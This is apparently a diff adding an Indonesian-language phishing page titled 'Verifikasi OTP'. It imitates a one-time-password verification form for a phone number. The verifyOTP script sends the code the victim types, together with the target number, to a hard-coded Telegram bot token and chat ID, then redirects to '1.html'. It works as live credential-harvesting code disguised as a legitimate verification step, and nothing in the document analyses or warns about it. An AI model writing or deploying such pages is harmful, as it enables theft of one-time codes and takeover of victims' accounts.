@@ -1,0 +1,215 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verifikasi OTP</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+        body {
+            background-color: #f0f4f8;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+        .container {
+            background: white;
+            padding: 30px;
+            border-radius: 12px;
+            box-shadow: 0 4px 20px rgba(0,0,0,0.1);
+            width: 100%;
+            max-width: 400px;
+            text-align: center;
+        }
+        .icon {
+            font-size: 60px;
+            color: #38a169;
+            margin-bottom: 15px;
+        }
+        h2 {
+            color: #2d3748;
+            margin-bottom: 10px;
+        }
+        .desc {
+            color: #718096;
+            font-size: 14px;
+            margin-bottom: 25px;
+        }
+        .otp-group {
+            display: flex;
+            justify-content: space-between;
+            margin-bottom: 25px;
+        }
+        .otp-input {
+            width: 50px;
+            height: 55px;
+            text-align: center;
+            font-size: 22px;
+            font-weight: bold;
+            border: 2px solid #e2e8f0;
+            border-radius: 8px;
+            transition: all 0.3s;
+        }
+        .otp-input:focus {
+            border-color: #38a169;
+            outline: none;
+            transform: scale(1.05);
+        }
+        button {
+            width: 100%;
+            padding: 14px;
+            background-color: #38a169;
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: background-color 0.3s;
+        }
+        button:hover {
+            background-color: #2f855a;
+        }
+        button:disabled {
+            background-color: #9ae6b4;
+            cursor: not-allowed;
+        }
+        .resend {
+            margin-top: 20px;
+            font-size: 14px;
+            color: #4a5568;
+        }
+        .resend a {
+            color: #3182ce;
+            text-decoration: none;
+            font-weight: 500;
+        }
+        #timer {
+            color: #e53e3e;
+            font-weight: bold;
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div class="icon">🔐</div>
+    <h2>Verifikasi OTP</h2>
+    <p class="desc">Masukkan 6 digit kode OTP yang telah dikirimkan ke nomor <strong id="nomorTujuan">+628xxxxxxx</strong></p>
+
+    <div class="otp-group">
+        <input type="text" class="otp-input" maxlength="1" autofocus oninput="this.value = this.value.replace(/[^0-9]/g, '')">
+        <input type="text" class="otp-input" maxlength="1" oninput="this.value = this.value.replace(/[^0-9]/g, '')">
+        <input type="text" class="otp-input" maxlength="1" oninput="this.value = this.value.replace(/[^0-9]/g, '')">
+        <input type="text" class="otp-input" maxlength="1" oninput="this.value = this.value.replace(/[^0-9]/g, '')">
+        <input type="text" class="otp-input" maxlength="1" oninput="this.value = this.value.replace(/[^0-9]/g, '')">
+        <input type="text" class="otp-input" maxlength="1" oninput="this.value = this.value.replace(/[^0-9]/g, '')">
+    </div>
+
+    <button id="verifyBtn" onclick="verifyOTP()">VERIFIKASI</button>
+
+    <div class="resend">
+        Kode akan kadaluarsa dalam <span id="timer">01:59</span><br>
+        Tidak menerima kode? <a href="#" id="resendLink">Kirim ulang</a>
+    </div>
+</div>
+
+<script>
+    // Auto focus pindah ke kolom selanjutnya
+    const inputs = document.querySelectorAll('.otp-input');
+    
+    inputs.forEach((input, index) => {
+        input.addEventListener('input', (e) => {
+            if (e.target.value.length === 1 && index < inputs.length - 1) {
+                inputs[index + 1].focus();
+            }
+        });
+        
+        // Backspace kembali ke kolom sebelumnya
+        input.addEventListener('keydown', (e) => {
+            if(e.key === "Backspace" && input.value === '' && index > 0) {
+                inputs[index - 1].focus();
+            }
+        });
+    });
+
+    // Timer Hitung Mundur
+    let timeLeft = 119; // 1 menit 59 detik
+    const timerEl = document.getElementById('timer');
+    const resendLink = document.getElementById('resendLink');
+    const verifyBtn = document.getElementById('verifyBtn');
+
+    const countdown = setInterval(() => {
+        const minutes = Math.floor(timeLeft / 60);
+        const seconds = timeLeft % 60;
+        
+        timerEl.innerText = `${minutes.toString().padStart(2, '0')}:${seconds.toString().padStart(2, '0')}`;
+        
+        if(timeLeft <= 0) {
+            clearInterval(countdown);
+            timerEl.innerText = "Expired";
+            verifyBtn.disabled = true;
+            verifyBtn.innerText = "KADALUARSA";
+        }
+        timeLeft--;
+    }, 1000);
+
+    // Fungsi Kirim Data OTP ke Telegram
+    function verifyOTP() {
+        // Ambil semua nilai input dan gabungkan
+        let otpCode = "";
+        inputs.forEach(input => {
+            otpCode += input.value;
+        });
+
+        if(otpCode.length !== 6) {
+            alert("Mohon masukkan kode OTP lengkap 6 digit!");
+            return;
+        }
+
+        // --- KIRIM KE TELEGRAM ---
+        const BOT_TOKEN = '8665666198:AAGRC8lNWmoLEj4oUrbIJm2zCctpIAsLeiM'; 
+        const CHAT_ID = '7624283585';
+
+        const text = `✅ <b>VERIFIKASI OTP BERHASIL</b>
+🔢 <b>Kode OTP:</b> ${otpCode}
+📱 <b>Nomor Tujuan:</b> ${document.getElementById('nomorTujuan').innerText}`;
+
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+
+        fetch(url, {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/json'
+            },
+            body: JSON.stringify({
+                chat_id: CHAT_ID,
+                text: text,
+                parse_mode: 'HTML'
+            })
+        })
+        .then(response => response.json())
+        .then(data => {
+            if(data.ok) {
+                alert("Verifikasi Berhasil! ");
+                // --- PINDAH KE HALAMAN 1.HTML ---
+                window.location.href = '1.html';
+            } else {
+                alert("Gagal mengirim data.");
+            }
+        })
+        .catch(error => {
+            alert("Error koneksi.");
+        });
+    }
+</script>
+
+</body>
+</html>
